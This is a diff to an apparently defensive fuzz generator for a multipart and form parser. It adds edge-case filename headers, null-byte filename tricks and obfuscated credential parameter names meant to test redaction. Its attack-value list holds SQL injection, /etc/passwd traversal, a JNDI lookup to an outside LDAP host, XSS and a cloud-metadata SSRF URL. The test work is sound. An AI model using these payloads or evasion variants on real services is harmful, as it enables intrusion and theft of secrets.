@@ -579,6 +579,10 @@ DISPOSITIONS = ('form-data; name="{n}"', 'form-data; name="{n}"', 'form-data; na
                 'form-data; name="{n}"; filename="{f}" ', 'form-data;; name="{n}"; filename="{f}"', 'form-data; name="{n}"; filename="{f}"; x', 'form-data; name="{n}"; filename=a.b;c',
                 'form-data; NAME="{n}"; FILENAME="{f}"; FILENAME*=UTF-8\'\'x', 'form-data; name="{n}"; filename="' + "a" * 2000 + '"',
                 'form-data; name="{n}"; filename="' + "a" * 2020 + '"', 'form-data; name=""; filename="{f}"', "form-data; name=a b; filename=x",
+                # a file name that is empty and is not written the plain way
+                'form-data; name="{n}"; filename', 'form-data; name="{n}"; filename=', 'form-data; name="{n}"; filename= ; filename=\t', 'form-data; name="{n}"; filename=""; filename="x"',
+                "form-data; name=\"{n}\"; filename; filename*=''y; x=1", "form-data; name=\"{n}\"; filename=\"\"; filename*=utf-8''; x=1", 'form-data; name="{n}"; filename=" "',
+                "form-data; name=\"{n}\"; filename='' ", "form-data; name=\"{n}\"; filename*=utf-8''; filename*=''", 'form-data; name="{n}"; FILENAME=""; x',
                 # lines longer than the 2,048 bytes that are read
                 'form-data; x="' + "a" * 2100 + '"; name="{n}"; filename="{f}"', 'form-data; name="{n}"; filename="{f}"; x=' + "a" * 2100,
                 'form-data; name="{n}"; y=' + "a" * 1985 + '; filename="{f}"', 'form-data; name="{n}"; filename="' + "a" * 2100 + '"',
@@ -598,7 +602,12 @@ PLAIN_DISPOSITIONS = ('form-data; name="{n}"; filename="{f}"', 'form-data; name=
                       "form-data; name={n}; filename={f}; filename*=utf-8''{f}", 'Form-Data;name="{n}";FileName="{f}"', 'form-data; filename="{f}"; name="{n}"',
                       "form-data; name=\"{n}\"; filename=\"{f}\"; filename*=utf-8'en'{f}", 'form-data; name="f"; filename="a.png"', "form-data; name=f; filename=a.png",
                       "form-data; name=f; filename=a.png; filename*=utf-8''a.png", "form-data; name=f; filename=a.png; filename*=utf-8''",
-                      'form-data; name="f"; filename=""', "form-data; name=f; filename*=utf-8''a.png")
+                      'form-data; name="f"; filename=""', "form-data; name=f; filename*=utf-8''a.png",
+                      # a file name that is empty, in every way of writing one, and names with apostrophes in them
+                      'form-data; name="{n}"; filename=""', "form-data; name={n}; filename*=utf-8''", "form-data; name=\"{n}\"; filename=\"\"; filename*=utf-8''",
+                      "form-data; name={n}; filename*=''", "form-data; name={n}; filename*='", "form-data; name={n}; filename*=''y", "form-data; name={n}; filename*=utf-8'en'",
+                      "form-data; name=\"{n}\"; filename=\"a'b'\"", "form-data; name=\"{n}\"; filename=\"''\"", "form-data; name=\"{n}\"; filename=\"a'b'c\"",
+                      "form-data; name=\"{n}\"; filename=\"'\"")
 HEADER_LINES = (b"Content-Type: image/png", b"Content-Type: image/png", b"Content-Type: application/octet-stream", b"Content-Length: 3", b"X-A: \tb\xff", b"X-A:",
                 b"Content-Type: text/plain; charset=utf-8", b"X: y", b"X-Note: 1' union select", b"content-disposition: form-data; name=second",
                 b"Content-Disposition: attachment; filename=second.txt", b": ", b"\t", b"no colon here", b"X A: b", b"X-A: b\x7f", b"X-A: \tb\xff", b"X-A: b\x01", b" folded: line",
@@ -687,7 +696,8 @@ def part_of(rng, hostile, marker, eol, n):
                                                    b" " + marker + b"\r\n", b"\r\n" + marker + b";\r\n", b"\r\n" + marker[:-1] + b"\r\n", b"\r\n" + marker.lower() + b"\r\n",
                                                    b"\r\n" + marker[1:] + b"\r\n", b"\n\r" + marker + b"\r\n")) + hidden
     elif roll < 0.9:
-        content = rng.choice((b"v\r\n", b"v\n", b"v\r", b"\r\n", b"\n", b"\n\n", b"\r\n\r\n", b"v\r\n\r\n", b"a\x00b", b"report.pdf%00.php", b"\x00"))
+        content = rng.choice((b"v\r\n", b"v\n", b"v\r", b"\r\n", b"\n", b"\n\n", b"\r\n\r\n", b"v\r\n\r\n", b"a\x00b", b"report.pdf%00.php", b"\x00", b"a\x00b",
+                              b"report.pdf\x00.php", b"\x00\x00", b"%0\x000"))
     elif roll < 0.96:
         content = rng.choice(ATTACKS_SENT)
     else:
@@ -712,9 +722,12 @@ def plain_form(rng, hostile, marker):
         if roll < 0.45:
             content = rng.choice(ATTACKS_SENT + (b"v", b"", b"a b", "\uac00".encode(), b"a\x00b"))
             return b'Content-Disposition: form-data; name="n%d"\r\n\r\n' % n + content + b"\r\n"
-        name = rng.choice((b'"a.png"', b'"photo 1.png"', b"a.png", b'"\xec\x82\xac\xec\xa7\x84.jpg"', b'""', b"a.png; filename*=utf-8''a.png", b"a.png; filename*=utf-8''"))
+        # A file as clients name one; and, plainly written too, a name that is empty or that not every application knows.
+        named = rng.choice((b'; filename="a.png"', b'; filename="a.png"', b'; filename="photo 1.png"', b"; filename=a.png", b'; filename="\xec\x82\xac\xec\xa7\x84.jpg"',
+                            b"; filename=a.png; filename*=utf-8''a.png", b"; filename=a.png; filename*=utf-8''", b'; filename=""', b"; filename*=utf-8''%ED%95%9C.png",
+                            b"; filename*=utf-8''", b"; filename=\"\"; filename*=utf-8''", b"; filename*=''y", b"; filename=\"a'b'\""))
         extra = rng.choice((b"", b"Content-Type: image/png\r\n", b"Content-Type: application/octet-stream\r\nContent-Length: 3\r\n", b"Content-Transfer-Encoding: base64\r\n"))
-        return b'Content-Disposition: form-data; name="f%d"; filename=' % n + name + b"\r\n" + extra + b"\r\n" + rng.choice(BINARY + ATTACKS_SENT) + b"\r\n"
+        return b'Content-Disposition: form-data; name="f%d"' % n + named + b"\r\n" + extra + b"\r\n" + rng.choice(BINARY + ATTACKS_SENT) + b"\r\n"
 
     pieces = [marker + b"\r\n" + plain_part(n) for n in range(rng.randint(1, 5))]
     before, after = b"", marker + b"--" + rng.choice((b"\r\n", b"\r\n", b""))
@@ -758,7 +771,7 @@ def multipart(rng, hostile):
         return marker + rng.choice((b" ", b"\t\t", b" \t ", b"--", b"-- \t", b" x", b"x", b"--x", b"-", b"\r", b"\x0b", b"--\r")) + end
 
     parts = []
-    count = rng.choice((199, 200, 201, 260)) if rng.random() < 0.04 else rng.choice((0, 1, 2, 3, 3, 4, 5, 12))
+    count = rng.choice((199, 200, 201, 260)) if rng.random() < 0.08 else rng.choice((0, 1, 2, 3, 3, 4, 5, 12))
     many = count > 100 and rng.random() < 0.7                   # two hundred ordinary fields, and what comes with and after the last that is taken apart
     for n in range(count):
         if many and n < count - 2:
@@ -1000,7 +1013,12 @@ CREDENTIAL_NAMES = ("password", "password", "Password", "PASSWORD", "pass%77ord"
                     "\uff54\uff4f\uff4b\uff45\uff4e", "pass+word", "passw", "token+", "+token", "reset_token", "x-secret-y", "apikey", "passwd", "TOKEN", "\u0130token", "token\u00e9",
                     "pass%2577ord", "api%5Fkey", "to&#107;en", "secret%00", "PASSWD[]", "my.token.value", "tok%2565n", "tok%252565n", "tok%25252565n", "pass%E2%80%8Bword",
                     "PASS%57ORD", "pass%00word", "pass/**/word", "to\u0301ken", "x" * 123 + "token", "x" * 124 + "token", "x" * 125 + "token", "x" * 130 + "token", "%74oken[]",
-                    "TOKEN\u0130", "\uff30\uff21\uff33\uff33\uff37\uff2f\uff32\uff24", "pass%C2%ADword", "pa%73sword%20", "to%EF%BD%8Ben", "&#x74;oken")
+                    "TOKEN\u0130", "\uff30\uff21\uff33\uff33\uff37\uff2f\uff32\uff24", "pass%C2%ADword", "pa%73sword%20", "to%EF%BD%8Ben", "&#x74;oken",
+                    # around and beyond the 128 characters a name is cut to among the parameters: the word at, across and after the cut
+                    "x" * 122 + "token", "x" * 126 + "token", "x" * 127 + "token", "x" * 128 + "token", "x" * 129 + "token", "x" * 300 + "password", "token" + "x" * 300,
+                    "x" * 124 + "tok%2565n", "x" * 120 + "tok%2565n", "x" * 124 + "\uff54\uff4f\uff4b\uff45\uff4e", "x" * 122 + "tok%65n[]", "x" * 127 + "[token]",
+                    "x" * 126 + "to&#107;en", "X" * 124 + "TOKEN", "x" * 120 + "pass%E2%80%8Bword", "x" * 124 + "pass%57ord", "x" * 16381 + "token", "\u00e9" * 124 + "token",
+                    "x" * 125 + "+token", "x" * 124 + "to%6ben[3]")
 ORDINARY_NAMES = ("q", "id", "page", "next", "user", "username", "name", "tab", "sort", "", " ", "a[]", "k%65y", "pass", "word", "tok", "en")
 ATTACK_VALUES = ("1'+union+select+password+from+users--", "../../../etc/passwd", "'+or+1=1--", "x%00.php", "${jndi:ldap://203.0.113.1/a}", "%3Cscript%3Ealert(1)%3C/script%3E",
                  "1;select+pg_sleep(5)", "..%2f..%2fetc%2fpasswd", "un/**/ion+sel/**/ect", "{{7*7}}", "http://169.254.169.254/latest/meta-data/")
